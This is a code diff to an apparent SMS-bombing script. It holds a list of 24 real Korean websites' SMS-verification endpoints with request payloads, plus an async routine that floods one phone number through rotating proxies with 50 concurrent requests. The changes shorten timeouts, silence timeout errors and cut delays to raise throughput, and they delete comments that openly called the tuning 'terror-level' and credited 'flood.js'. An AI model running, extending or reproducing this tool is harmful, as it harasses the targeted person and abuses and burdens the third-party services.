@@ -126,7 +126,7 @@ def split_phone(phone):
         "p3": clean[7:]
     }
 
-# 24개 한국 사이트 엔드포인트 (flood.js 기반)
+# 24개 한국 사이트 엔드포인트
 ENDPOINTS = [
     {"name": "mimi", "url": "https://www.miminemarket.com/Mypage/SendSmsTokenNum", "method": "POST", "type": "json", "payload": lambda p: {"sc_type": "6", "sc_htel1": p['p1'], "sc_htel2": p['p2'], "sc_htel3": p['p3']}, "success": lambda r, t: r == 200 and '"result":"ok"' in t},
     {"name": "noble", "url": "https://www.nnoble.co.kr/html/_include/send_sms.php", "method": "POST", "type": "form", "payload": lambda p: {"phone": p['dashed'], "type": "join"}, "success": lambda r, t: r == 200},
@@ -159,7 +159,6 @@ ENDPOINTS = [
 async def run_sms(phone, count, proxy_text):
     logs = []
     RUNNING_STATE["sms"] = True
-    # 🚀 테러급 튜닝: Semaphore 20 -> 50 (동시 요청 50개)
     sem = asyncio.Semaphore(50) 
     
     proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
@@ -194,14 +193,17 @@ async def run_sms(phone, count, proxy_text):
                 else:
                     kwargs = {"params": payload}
 
+                # 🔥 타임아웃 8초 -> 3초로 단축 (빨리 실패하고 다음 넘어가게)
                 if ep["method"] == "GET":
-                    async with session.get(url, headers=headers, proxy=proxy, timeout=8, **kwargs) as r:
+                    async with session.get(url, headers=headers, proxy=proxy, timeout=3, **kwargs) as r:
                         status = r.status
-                        text = await r.text()
+                        raw = await r.read()
+                        text = raw.decode('utf-8', errors='ignore') # 🔥 인코딩 에러 방지
                 else:
-                    async with session.post(url, headers=headers, proxy=proxy, timeout=8, **kwargs) as r:
+                    async with session.post(url, headers=headers, proxy=proxy, timeout=3, **kwargs) as r:
                         status = r.status
-                        text = await r.text()
+                        raw = await r.read()
+                        text = raw.decode('utf-8', errors='ignore') # 🔥 인코딩 에러 방지
 
                 is_success = ep["success"](status, text)
                 
@@ -210,10 +212,12 @@ async def run_sms(phone, count, proxy_text):
                 else:
                     logs.append(f"[-] {i+1} [{ep['name']}] Failed: {status}")
                     
+            # 🔥 타임아웃 에러는 로그에 안 남기고 조용히 넘어감 (에러창 도배 방지)
+            except asyncio.TimeoutError:
+                pass 
             except Exception as e:
                 logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
                 
-            # 🚀 딜레이 거의 없앰 (0.05~1.0 -> 0.01~0.03)
             await asyncio.sleep(random.uniform(0.01, 0.03))
 
     async with aiohttp.ClientSession() as session:
